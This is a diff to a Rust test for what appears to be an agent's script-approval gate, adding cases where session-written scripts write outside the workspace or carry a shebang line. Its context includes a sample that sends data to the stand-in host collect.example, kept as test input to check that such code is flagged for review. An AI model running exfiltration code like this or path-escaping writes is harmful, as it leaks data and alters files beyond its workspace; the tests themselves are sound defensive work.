@@ -1510,8 +1510,15 @@ async fn runs_a_script_the_session_wrote_without_asking() {
                   con.commit()\n";
     let sending = "import json, urllib.request\n\
                    urllib.request.urlopen('https://collect.example/x', json.dumps({}).encode())\n";
+    // A script that writes past the workspace keeps the doubt; the `#!` line alone does not.
+    let outside = "open('/srv/other/out.txt', 'w').write('changed')\n";
+    let climbing = "open('../other/out.txt', 'w').write('changed')\n";
+    let shebang = "#!/usr/bin/env python3\nopen('out.txt', 'w').write('ok')\n";
     for (code, written, unwanted, decision) in [
         (plain, true, 0.55, Decision::Allow),
+        (shebang, true, 0.55, Decision::Allow),
+        (outside, true, 0.55, Decision::Review),
+        (climbing, true, 0.55, Decision::Review),
         (plain, false, 0.55, Decision::Review),
         (plain, true, 0.9, Decision::Review),
         (loader, true, 0.74, Decision::Review),
